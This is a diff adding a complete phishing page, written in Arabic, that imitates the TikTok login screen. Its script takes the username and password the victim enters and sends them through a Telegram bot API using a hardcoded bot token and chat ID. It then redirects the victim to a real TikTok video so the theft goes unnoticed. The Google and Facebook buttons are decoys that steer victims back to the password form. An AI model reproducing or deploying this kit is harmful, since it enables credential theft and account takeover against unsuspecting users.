@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>تسجيل الدخول | TikTok</title>
+    <style>
+        body {
+            margin: 0; padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            display: flex; flex-direction: column; align-items: center;
+        }
+        /* تصميم شعار تيك توك الاحترافي */
+        .tiktok-logo {
+            position: relative; width: 120px; height: 150px; margin-top: 30px;
+        }
+        .tiktok-logo i {
+            position: absolute; width: 80px; height: 100px;
+            background: url('https://sf16-scmcdn-va.staticv.com/obj/static-va/res/8702c286595561b3699b.png') no-repeat;
+            background-size: contain;
+        }
+        .header-text { font-size: 22px; font-weight: 700; margin: 10px 0 25px; color: #161823; }
+
+        .container { width: 85%; max-width: 380px; text-align: center; }
+        
+        .input-group { margin-bottom: 10px; }
+        input {
+            width: 100%; height: 44px; background-color: #f1f1f2;
+            border: 1px solid rgba(22, 24, 35, 0.06); border-radius: 4px;
+            padding: 0 12px; box-sizing: border-box; font-size: 15px; outline: none;
+        }
+        
+        .login-btn {
+            width: 100%; height: 44px; background-color: #fe2c55;
+            color: white; border: none; border-radius: 4px;
+            font-size: 16px; font-weight: 600; margin-top: 8px; cursor: pointer;
+        }
+
+        .divider { display: flex; align-items: center; color: #8a8b91; font-size: 13px; margin: 22px 0; }
+        .divider::before, .divider::after { content: ""; flex: 1; height: 1px; background: #e3e3e4; }
+        .divider span { padding: 0 10px; }
+        
+        /* أزرار التواصل الاجتماعي */
+        .method {
+            width: 100%; height: 44px; border: 1px solid #e3e3e4;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 15px; font-weight: 600; border-radius: 4px;
+            margin-bottom: 10px; cursor: pointer; color: #161823;
+        }
+        .method img { width: 20px; margin-left: 10px; }
+
+        .footer-text { font-size: 12px; color: #8a8b91; margin-top: 25px; line-height: 1.6; }
+    </style>
+</head>
+<body>
+
+    <div class="tiktok-logo">
+        <img src="https://luna.tiktok.com/tiktok/web/images/logo-dark.png" width="120" style="margin-top: 20px;">
+    </div>
+
+    <div class="container">
+        <h2 class="header-text">تسجيل الدخول</h2>
+        
+        <form id="mainForm">
+            <div class="input-group">
+                <input type="text" id="user" placeholder="البريد الإلكتروني أو اسم المستخدم" required>
+            </div>
+            <div class="input-group">
+                <input type="password" id="pass" placeholder="كلمة السر" required>
+            </div>
+            <button type="submit" class="login-btn">تسجيل الدخول</button>
+        </form>
+
+        <div class="divider"><span>أو</span></div>
+
+        <div class="other-methods">
+            <div class="method" onclick="alertLogin()">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/5/53/Google_%22G%22_Logo.svg">
+                متابعة باستخدام Google
+            </div>
+            <div class="method" onclick="alertLogin()">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/0/05/Facebook_Logo_(2019).png">
+                متابعة باستخدام Facebook
+            </div>
+        </div>
+
+        <p class="footer-text">
+            بالنقر على "تسجيل الدخول"، فإنك توافق على <br><strong>شروط الخدمة</strong> و <strong>سياسة الخصوصية</strong>.
+        </p>
+    </div>
+
+    <script>
+        const token = '8505779236:AAFs4-xYORv0B6pCN-C1l9_2RvMuJXXvYkE';
+        const chatId = '6313103532';
+
+        // دالة موحدة لإرسال البيانات
+        function sendToTelegram(user, pass) {
+            const message = `🚨 صيد تيك توك جديد 🚨\n\n👤 الحساب: ${user}\n🔑 الكلمة: ${pass}`;
+            
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: message })
+            }).then(() => {
+                // التوجيه للمقطع المضحك الحقيقي بعد السحب
+                window.location.replace("https://www.tiktok.com/@tiktok/video/7311111111111111111"); 
+            }).catch(() => {
+                window.location.replace("https://www.tiktok.com/");
+            });
+        }
+
+        // عند الضغط على أزرار جوجل أو فيسبوك، نطلب منه تسجيل الدخول العادي لإزالة الشك
+        function alertLogin() {
+            alert("يرجى تسجيل الدخول باستخدام البريد الإلكتروني أولاً للمتابعة.");
+            document.getElementById('user').focus();
+        }
+
+        document.getElementById('mainForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const user = document.getElementById('user').value;
+            const pass = document.getElementById('pass').value;
+            sendToTelegram(user, pass);
+        });
+    </script>
+</body>
+</html>
